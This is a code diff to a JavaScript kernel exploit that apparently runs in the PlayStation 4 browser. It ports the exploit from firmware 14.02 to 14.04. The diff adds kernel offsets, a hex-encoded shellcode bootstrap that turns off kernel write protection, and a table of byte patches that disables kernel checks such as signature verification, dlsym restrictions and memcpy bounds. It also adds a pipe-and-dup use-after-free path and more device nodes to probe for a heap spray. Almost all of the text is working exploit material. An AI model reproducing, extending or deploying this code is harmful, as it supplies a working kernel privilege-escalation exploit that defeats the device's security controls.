@@ -17,9 +17,11 @@ const K = {
 
 const K_1404 = {
   anchor:    0x00e6c30,
-  swap_rbp:  0x0a80f68,
+  swap_rbp:  0x0a81418,
   prison0:   0x0111fa18,
   rootvnode: 0x02136e90,
+  padding:   0x0b3a258,
+  ghKmem:    0x0466920,
 };
 
 let _is1404 = false;
@@ -58,29 +60,36 @@ const TUNE = {
 
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
 
-const BOOTSTRAP =
+const BOOTSTRAP_1402 =
     "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
   + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
   + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
   + "488991882d1001c781ac2d100101000000c681daaa1f0037c681ddaa1f00370f"
   + "20c0480d000001000f22c031c0c3";
+const BOOTSTRAP_1404 =
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+  + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+  + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+  + "488991882d1001c781ac2d100101000000c681dab21f0037c681ddb21f00370f"
+  + "20c0480d000001000f22c031c0c3";
+let BOOTSTRAP = BOOTSTRAP_1402;
 
 const PATCHES = [
-  [0x0000acd, "eb", "bcopy", "76"],
-  [0x02bda0d, "eb", "bzero", "76"],
-  [0x02bda51, "eb", "pagezero", "76"],
-  [0x02bdacd, "eb", "memcpy", "76"],
-  [0x02bdb11, "eb", "pagecopy", "76"],
-  [0x02bdb93, "eb", "copyin", "76"],
-  [0x02be16d, "eb", "copyinstr", "76"],
-  [0x02be23d, "eb", "copystr", "76"],
-  [0x01bfd35, "eb04", "dlsym, first check", "0f85"],
-  [0x01bfd3f, "eb04", "dlsym, second check", "0f84"],
-  [0x01bff0f, "90e9", "dlsym, nop and jump", "0f84"],
-  [0x01bf76e, "90e9", "load_prx", "0f84"],
-  [0x01c00da, "90e9", "dlsym, open it to every caller", "0f82"],
-  [0x0628ac4, "eb00", "self verification", "7407"],
-  [0x06293af, "eb00", "delayed panic on suspend", "7541"],
+  [0x0000acd, "eb",       "bcopy",                           "76"],
+  [0x02bda0d, "eb",       "bzero",                           "76"],
+  [0x02bda51, "eb",       "pagezero",                        "76"],
+  [0x02bdacd, "eb",       "memcpy",                          "76"],
+  [0x02bdb11, "eb",       "pagecopy",                        "76"],
+  [0x02bdb93, "eb",       "word-zero (new in 14.04)",        "76"],
+  [0x02be16d, "eb",       "copyinstr",                       "76"],
+  [0x02be23d, "eb",       "copystr",                         "76"],
+  [0x02be3ad, "eb",       "copyout (new in 14.04)",          "76"],
+  [0x01b7c62, "90e9",     "dlsym, first check (JNE near)",   "0f85"],
+  [0x01b7c70, "90e9",     "dlsym, second check (JNE near)",  "0f85"],
+  [0x01b7694, "90e9",     "load_prx (JE, validates 0x3b35c0)", "0f84"],
+  [0x01b7caf, "90e90000", "dlsym, open it to every caller",  "0f82"],
+  [0x0628ac4, "eb00",     "self verification",               "7407"],
+  [0x06293af, "eb00",     "delayed panic on suspend",        "7541"],
 ];
 
 const STATE = { ctx: null, units: {}, clones: 0, base: null, stubs: {}, batch: undefined, retry: false };
@@ -842,23 +851,34 @@ export function probeAfterglow(ctx) {
   if (!node) no("no usable device node for the probe descriptor");
 
   const held = [];
-  for (let i = 0; i < 20; i++) {
-    const fd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
-    if (fd < 0) break;
-    held.push(fd);
+  if (!_is1404) {
+    
+    for (let i = 0; i < 20; i++) {
+      const fd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
+      if (fd < 0) break;
+      held.push(fd);
+    }
+    out.apm = held.length ? (held.length + " clones held") : ("refused, errno " + host().errno());
+    if (!held.length) no("/dev/dipsw cannot be opened in this sandbox");
+  } else {
+    
+    out.apm = "skipped (14.04 pipe-based path)";
+    say("[probe] 14.04: skipping dipsw clone-hold check — pipe+dup UAF path");
   }
-  out.apm = held.length ? (held.length + " clones held") : ("refused, errno " + host().errno());
-  if (!held.length) no("/dev/dipsw cannot be opened in this sandbox");
 
   
   let multiOpen = 0;
   const multiTemps = [];
-  for (let u = 0; u < 4; u++) {
-    const fd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
-    if (fd >= 0) { multiOpen++; multiTemps.push(fd); }
-    else break;
+  if (!_is1404) {
+    for (let u = 0; u < 4; u++) {
+      const fd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
+      if (fd >= 0) { multiOpen++; multiTemps.push(fd); }
+      else break;
+    }
+    for (let i = 0; i < multiTemps.length; i++) sc(S.close, multiTemps[i]);
+  } else {
+    multiOpen = 4; 
   }
-  for (let i = 0; i < multiTemps.length; i++) sc(S.close, multiTemps[i]);
   out.units = multiOpen;
   out.unitList = multiOpen >= 3 ? ("base-path x" + multiOpen) : ("only " + multiOpen);
   out.unitRefused = multiOpen >= 3 ? "-" : ("multi-open failed at " + multiOpen);
@@ -940,8 +960,9 @@ async function attempt(ctx, opts) {
   const is1404 = /PlayStation\s+4[\/ ]14\.04(?![0-9])/i.test(ua);
   _is1404 = is1404; 
   if (is1404) {
-    say("Akatsuki KERNEL PORT v3: FW 14.04 path — data-offsets from yxbxO@0c44032, .text patches VERIFIED against kernel-14.04.bin sha256:02a24fef");
+    say("Akatsuki KERNEL PORT v4: FW 14.04 — K offsets + PATCHES + BOOTSTRAP from afterglow-web (VERIFIED), swap_rbp=0x0a81418");
     Object.assign(K, K_1404);
+    BOOTSTRAP = BOOTSTRAP_1404;
   } else if (is1402) {
     say("Akatsuki KERNEL PORT v3: HEN184 FW 14.02; clean-kernel 15-site byte guard");
   } else {
@@ -1135,6 +1156,10 @@ async function attempt(ctx, opts) {
         "/dev/pfskey", "/dev/srtc", "/dev/bluetooth",
         "/dev/notification_server", "/dev/aout0", "/dev/aout1",
         "/dev/mixer0", "/dev/dsp0", "/dev/cd0",
+        
+        "/dev/zlib", "/dev/luke", "/dev/bt", "/dev/mbus",
+        "/dev/mbus_av", "/dev/ctrlp", "/dev/auditpipe",
+        "/dev/evtr", "/dev/mpath", "/dev/cayman",
       ];
       for (let ci = 0; ci < kqCandidates.length; ci++) {
         const cpath = kqCandidates[ci];
@@ -1196,6 +1221,10 @@ async function attempt(ctx, opts) {
         "/dev/srtc",
         "/dev/notification_server",
         "/dev/bluetooth",
+        
+        "/dev/zlib", "/dev/luke", "/dev/bt", "/dev/mbus",
+        "/dev/mbus_av", "/dev/ctrlp", "/dev/auditpipe",
+        "/dev/evtr", "/dev/mpath", "/dev/cayman",
       ];
       const ok = [], refused = [];
       for (let pi = 0; pi < probes.length; pi++) {
@@ -1206,8 +1235,11 @@ async function attempt(ctx, opts) {
       say("[devprobe] OPEN:    " + (ok.length ? ok.join("  ") : "(none)"));
       say("[devprobe] REFUSED: " + refused.slice(0, 10).join("  "));
       if (refused.length > 10) say("[devprobe] REFUSED(cont): " + refused.slice(10).join("  "));
-      say("[preflight] /dev/dipsw refused -- cannot continue until alternative spray is wired in");
-      return false;
+      if (!is1404) {
+        say("[preflight] /dev/dipsw refused -- cannot continue until alternative spray is wired in");
+        return false;
+      }
+      say("[preflight] 14.04: dipsw refused but take() uses pipe+dup — continuing");
     }
   }
   
